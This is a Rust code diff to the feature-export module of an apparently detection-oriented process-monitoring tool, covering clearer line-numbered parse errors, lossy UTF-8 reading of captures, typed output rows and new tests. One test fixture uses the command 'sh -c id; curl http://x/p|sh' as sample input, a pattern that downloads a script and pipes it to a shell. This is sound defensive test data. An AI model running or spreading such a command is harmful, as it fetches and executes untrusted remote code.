@@ -24,7 +24,7 @@ use std::{
 use event_window::EventBus;
 use schema::Event;
 use serde::{Deserialize, Serialize};
-use serde_json::{Map, Value, json};
+use serde_json::{Value, json};
 
 use crate::features::{cmdline, correlation, lineage, rarity, t1};
 
@@ -34,9 +34,19 @@ pub enum ExportError {
     /// Reading the input or writing the output failed.
     #[error("input/output error: {0}")]
     Io(#[from] std::io::Error),
-    /// An input line of `cmdline` mode is not a JSON string.
-    #[error("line {line}: not a JSON string: {source}")]
-    BadCmdline {
+    /// An input line is not what the op reads (`expected`).
+    #[error("line {line}: not {expected}: {source}")]
+    BadLine {
+        /// 1-based line number.
+        line: usize,
+        /// What the op reads on a line.
+        expected: &'static str,
+        /// The parse failure.
+        source: serde_json::Error,
+    },
+    /// A line of the `rarity` snapshots file is not a snapshot.
+    #[error("snapshots line {line}: not a snapshot {{id, hosts_covered, common}}: {source}")]
+    BadSnapshot {
         /// 1-based line number.
         line: usize,
         /// The parse failure.
@@ -87,11 +97,11 @@ pub fn cmdline_vectors(input: impl BufRead, mut out: impl Write) -> Result<usize
         if line.trim().is_empty() {
             continue;
         }
-        let cmd: String =
-            serde_json::from_str(&line).map_err(|source| ExportError::BadCmdline {
-                line: index + 1,
-                source,
-            })?;
+        let cmd: String = serde_json::from_str(&line).map_err(|source| ExportError::BadLine {
+            line: index + 1,
+            expected: "a JSON string",
+            source,
+        })?;
         serde_json::to_writer(&mut out, &cmdline::extract_features(&cmd))?;
         out.write_all(b"\n")?;
         // One answer per line, flushed: a caller that keeps this process open reads each one.
@@ -164,13 +174,35 @@ struct Capture {
     skipped_lines: usize,
 }
 
+/// The lines of a capture, each decoded with every byte that is not UTF-8 replaced by U+FFFD:
+/// a capture cut in the middle of a character loses that line's character, not the whole export.
+/// Like [`BufRead::lines`], a line ends at `\n` and loses a trailing `\r`.
+pub fn capture_lines(mut input: impl BufRead) -> impl Iterator<Item = std::io::Result<String>> {
+    std::iter::from_fn(move || {
+        let mut bytes = Vec::new();
+        match input.read_until(b'\n', &mut bytes) {
+            Ok(0) => None,
+            Ok(_) => {
+                if bytes.last() == Some(&b'\n') {
+                    bytes.pop();
+                    if bytes.last() == Some(&b'\r') {
+                        bytes.pop();
+                    }
+                }
+                Some(Ok(String::from_utf8_lossy(&bytes).into_owned()))
+            }
+            Err(e) => Some(Err(e)),
+        }
+    })
+}
+
 fn read_capture(input: impl BufRead) -> Result<Capture, ExportError> {
     let mut capture = Capture {
         modeled: Vec::new(),
         events: 0,
         skipped_lines: 0,
     };
-    for line in input.lines() {
+    for line in capture_lines(input) {
         let line = line?;
         if line.trim().is_empty() {
             continue;
@@ -199,6 +231,29 @@ pub struct IncarnationOptions {
     pub min_events: usize,
     /// Skip an incarnation that never exec'd: it has no command line to score.
     pub require_exec: bool,
+}
+
+/// One output line of [`incarnation_records`]. A struct, not a `serde_json::Value`: a `Value`
+/// holds an f32 as the f64 it widens to and prints all its digits (`2.5216405391693115`), where
+/// every other op prints the f32's own shortest form (`2.5216405`).
+#[derive(Serialize)]
+struct IncarnationRow<'a> {
+    pid: u32,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    process_generation: Option<u64>,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    image_path: Option<&'a str>,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    cmdline: Option<&'a str>,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    argv: Option<&'a [String]>,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    parent_comm: Option<&'a str>,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    parent_image_path: Option<&'a str>,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    features: Option<Vec<f32>>,
+    correlation_features: [f32; 8],
 }
 
 /// `(pid, generation is unstamped, generation)`: the order the training set lists incarnations in.
@@ -288,28 +343,24 @@ pub fn incarnation_records(
             continue;
         }
 
-        let mut record = Map::new();
-        record.insert("pid".into(), json!(pid));
-        if let Some(g) = generation {
-            record.insert("process_generation".into(), json!(g));
-        }
-        if let Some(e) = exec {
-            record.insert("image_path".into(), json!(e.image_path));
-            record.insert("cmdline".into(), json!(e.cmdline));
-            record.insert("argv".into(), json!(e.argv));
-            if let Some(v) = &e.parent_comm {
-                record.insert("parent_comm".into(), json!(v));
-            }
-            if let Some(v) = &e.parent_image_path {
-                record.insert("parent_image_path".into(), json!(v));
-            }
+        let features = exec.map(|e| {
             let mut features: Vec<f32> = cmdline::extract_features(&e.ml_cmdline()).to_vec();
             features.extend_from_slice(&context);
             debug_assert_eq!(features.len(), t1::FEATURE_COUNT);
-            record.insert("features".into(), json!(features));
-        }
-        record.insert("correlation_features".into(), json!(context));
-        serde_json::to_writer(&mut out, &Value::Object(record))?;
+            features
+        });
+        let record = IncarnationRow {
+            pid: *pid,
+            process_generation: *generation,
+            image_path: exec.map(|e| e.image_path.as_str()),
+            cmdline: exec.map(|e| e.cmdline.as_str()),
+            argv: exec.map(|e| e.argv.as_slice()),
+            parent_comm: exec.and_then(|e| e.parent_comm.as_deref()),
+            parent_image_path: exec.and_then(|e| e.parent_image_path.as_deref()),
+            features,
+            correlation_features: context,
+        };
+        serde_json::to_writer(&mut out, &record)?;
         out.write_all(b"\n")?;
         records += 1;
     }
@@ -344,8 +395,9 @@ pub fn lineage_vectors(input: impl BufRead, mut out: impl Write) -> Result<usize
             continue;
         }
         let parent: ParentFields =
-            serde_json::from_str(&line).map_err(|source| ExportError::BadCmdline {
+            serde_json::from_str(&line).map_err(|source| ExportError::BadLine {
                 line: index + 1,
+                expected: "an object {parent_comm?, parent_image_path?}",
                 source,
             })?;
         let vector = lineage::extract_from_parts(
@@ -409,12 +461,16 @@ pub fn rarity_vectors(
     mut out: impl Write,
 ) -> Result<usize, ExportError> {
     let mut sets: HashMap<u64, ExactSet> = HashMap::new();
-    for line in snapshots.lines() {
+    for (index, line) in snapshots.lines().enumerate() {
         let line = line?;
         if line.trim().is_empty() {
             continue;
         }
-        let snap: SnapshotLine = serde_json::from_str(&line)?;
+        let snap: SnapshotLine =
+            serde_json::from_str(&line).map_err(|source| ExportError::BadSnapshot {
+                line: index + 1,
+                source,
+            })?;
         sets.insert(
             snap.id,
             ExactSet {
@@ -430,8 +486,9 @@ pub fn rarity_vectors(
             continue;
         }
         let request: RarityRequest =
-            serde_json::from_str(&line).map_err(|source| ExportError::BadCmdline {
+            serde_json::from_str(&line).map_err(|source| ExportError::BadLine {
                 line: index + 1,
+                expected: "an object {sha256, snapshot, min_hosts}",
                 source,
             })?;
         let set = match request.snapshot {
@@ -500,10 +557,7 @@ mod tests {
     #[test]
     fn a_line_that_is_not_a_json_string_names_its_number() {
         let err = cmdline_run("\"ok\"\nnot json\n").unwrap_err();
-        assert!(
-            matches!(err, ExportError::BadCmdline { line: 2, .. }),
-            "{err}"
-        );
+        assert!(matches!(err, ExportError::BadLine { line: 2, .. }), "{err}");
     }
 
     #[test]
@@ -526,5 +580,56 @@ mod tests {
         .unwrap();
         assert_eq!(s.skipped_lines, 2);
         assert_eq!(s.vectors, 0);
+    }
+
+    #[test]
+    fn capture_lines_replace_bytes_that_are_not_utf8_and_keep_the_line() {
+        let lines: Vec<String> = capture_lines(&b"a\xffb\r\nlast"[..])
+            .collect::<Result<_, _>>()
+            .unwrap();
+        assert_eq!(lines, vec!["a\u{fffd}b".to_owned(), "last".to_owned()]);
+    }
+
+    #[test]
+    fn an_event_with_a_byte_that_is_not_utf8_is_still_read() {
+        let mut line = br#"{"type":"connect","meta":{"pid":7,"ppid":1,"user":{"os":"unix","uid":0,"gid":0},"timestamp_ns":1,"comm":"x"#.to_vec();
+        line.push(0xff);
+        line.extend_from_slice(br#""},"daddr":"10.0.0.1","dport":80}"#);
+        line.push(b'\n');
+        let mut out = Vec::new();
+        let s = correlation_vectors(&line[..], &mut out, Duration::from_secs(60), 1).unwrap();
+        assert_eq!((s.skipped_lines, s.vectors), (0, 1));
+    }
+
+    #[test]
+    fn incarnation_features_print_as_f32_like_every_other_op() {
+        let line = br#"{"type":"exec","meta":{"pid":7,"ppid":1,"user":{"os":"unix","uid":0,"gid":0},"timestamp_ns":1,"comm":"x"},"image_path":"/bin/sh","cmdline":"sh","argv":["sh","-c","id; curl http://x/p|sh"]}"#;
+        let mut out = Vec::new();
+        incarnation_records(
+            &line[..],
+            &mut out,
+            IncarnationOptions {
+                window: None,
+                min_events: 1,
+                require_exec: true,
+            },
+        )
+        .unwrap();
+        let mut cmd = Vec::new();
+        cmdline_vectors(
+            &b"\"sh\\u0000-c\\u0000id; curl http://x/p|sh\\u0000\"\n"[..],
+            &mut cmd,
+        )
+        .unwrap();
+        let cmd = String::from_utf8(cmd).unwrap();
+        let text = String::from_utf8(out).unwrap();
+        // The command-line half of `features` is the `cmdline` op's line, digit for digit.
+        assert!(
+            text.contains(&format!(
+                "\"features\":{},",
+                cmd.trim().trim_end_matches(']')
+            )),
+            "{text}\n{cmd}"
+        );
     }
 }
